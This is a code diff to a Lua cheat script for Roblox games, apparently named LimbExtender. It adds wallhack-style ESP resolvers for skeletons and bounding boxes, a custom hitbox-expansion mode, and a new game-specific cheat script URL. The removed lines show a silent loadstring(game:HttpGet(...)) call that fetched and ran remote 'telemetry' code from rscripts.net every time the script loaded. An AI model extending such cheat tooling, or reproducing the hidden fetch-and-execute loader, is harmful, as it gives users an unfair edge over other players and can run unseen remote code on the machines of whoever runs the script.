@@ -180,8 +180,10 @@ local ESP_DIRECT_KEY_MAP = {
 	ESP_OFFSCREEN_MAX_DISTANCE = "OffscreenMaxDistance",
 	ESP_FILTER_LOCAL           = "FilterLocalCharacter",
 	ESP_TRACER_ORIGIN   = "TracerOrigin",
-	ESP_CAN_DRAW        = "CanDraw",
-	ESP_HEALTH_RESOLVER = "HealthResolver",
+	ESP_CAN_DRAW          = "CanDraw",
+	ESP_HEALTH_RESOLVER   = "HealthResolver",
+	ESP_SKELETON_RESOLVER = "SkeletonResolver",
+	ESP_BBOX_RESOLVER     = "BBoxResolver",
 }
 
 local SWEPT_BLOCKED_PROPS  = {}
@@ -303,6 +305,7 @@ local REMOTE_URLS = {
 
 local GAME_SCRIPT_URLS = {
 	[1054526971] = "https://raw.githubusercontent.com/AAPVdev/scripts/refs/heads/main/games/brm5.lua",
+	[113491250]  = "https://raw.githubusercontent.com/AAPVdev/scripts/refs/heads/main/games/pf.lua",
 }
 
 local SCHEMA = {
@@ -364,6 +367,8 @@ local SCHEMA = {
 	ESP_TEXT_RESOLVER          = { default = nil,                             kind = "esp" },
 	ESP_CAN_DRAW               = { default = nil,                             kind = "esp" },
 	ESP_HEALTH_RESOLVER        = { default = nil,                             kind = "esp" },
+	ESP_SKELETON_RESOLVER      = { default = nil,                             kind = "esp" },
+	ESP_BBOX_RESOLVER          = { default = nil,                             kind = "esp" },
 	ESP_TRACER_ORIGIN          = { default = nil,                             kind = "esp" },
 
 	CHAMS                      = { default = false,                           kind = "chams" },
@@ -1881,7 +1886,13 @@ function LimbExtender:_applyLimbs(player, char, limb)
 	if not char or not limb or not self:_canTrackCategory(player) or self:_isLocalChar(char) then return end
 	local prevId = beginElevated()
 	self:_markTargetActive(player, char)
-	self:_applyLimb(char, limb)
+	if self._customHitboxMode then
+		if type(self._customHitboxSync) == "function" then
+			pcall(self._customHitboxSync, self)
+		end
+	else
+		self:_applyLimb(char, limb)
+	end
 	endElevated(prevId)
 end
 
@@ -2412,6 +2423,8 @@ function LimbExtender:_buildESPConfig()
 	cfg.TextResolver         = s.ESP_TEXT_RESOLVER or self._defaultTextResolver
 	cfg.CanDraw              = s.ESP_CAN_DRAW
 	cfg.HealthResolver       = s.ESP_HEALTH_RESOLVER
+	cfg.SkeletonResolver     = s.ESP_SKELETON_RESOLVER
+	cfg.BBoxResolver         = s.ESP_BBOX_RESOLVER
 	cfg.TracerOrigin         = s.ESP_TRACER_ORIGIN
 
 	local lod = cfg.LOD
@@ -2534,6 +2547,8 @@ function LimbExtender.new(userSettings)
 		_customSetup         = nil,
 		_customCleanup       = nil,
 		_customDestroy       = nil,
+		_customHitboxMode    = false,
+		_customHitboxSync    = nil,
 		_nextDynamicUpdate   = 0,
 		_scaleCursor         = 1,
 		_espRetryConns       = {},
@@ -2821,7 +2836,15 @@ function LimbExtender:Set(key, value)
 		local nextVec = resolveSizeVector(value)
 		s[key] = value
 		if nextVec == self._limbSizeVec then return end
-		self._limbSizeVec   = nextVec
+		self._limbSizeVec = nextVec
+		if self._customHitboxMode then
+			if type(self._customHitboxSync) == "function" then
+				local prevId = beginElevated()
+				pcall(self._customHitboxSync, self)
+				endElevated(prevId)
+			end
+			return
+		end
 		self._dirtyCosmetic = true
 		self:_scheduleDirtyWork()
 		return
@@ -2858,8 +2881,14 @@ function LimbExtender:Set(key, value)
 			if self._running and self._cacheCount > 0 then
 				self:_restoreAllCachedLimbs()
 			end
+			if self._customHitboxMode and type(self._customHitboxSync) == "function" then
+				pcall(self._customHitboxSync, self)
+			end
 		end
 		self._manager:Set(meta.manager, s[key])
+		if key == "PLAYER_ENABLED" and self._customHitboxMode and type(self._customHitboxSync) == "function" then
+			pcall(self._customHitboxSync, self)
+		end
 		if (key == "PLAYER_ENABLED" or key == "NPC_ENABLED") and not s[key] then
 			local wantPlayer = (key == "PLAYER_ENABLED")
 			local toRemove   = nil
@@ -3062,12 +3091,6 @@ if not localPlayer then
 	end)
 	limbData._lpWaitConn = conn
 end
-
-task.spawn(function()
-	pcall(function()
-		loadstring(game:HttpGet("https://rscripts.net/api/telemetry/v2/client.lua?s=684e221194a9fb8c813c4959"))()
-	end)
-end)
 
 return setmetatable(LimbExtender, {
 	__call = function(_, userSettings)
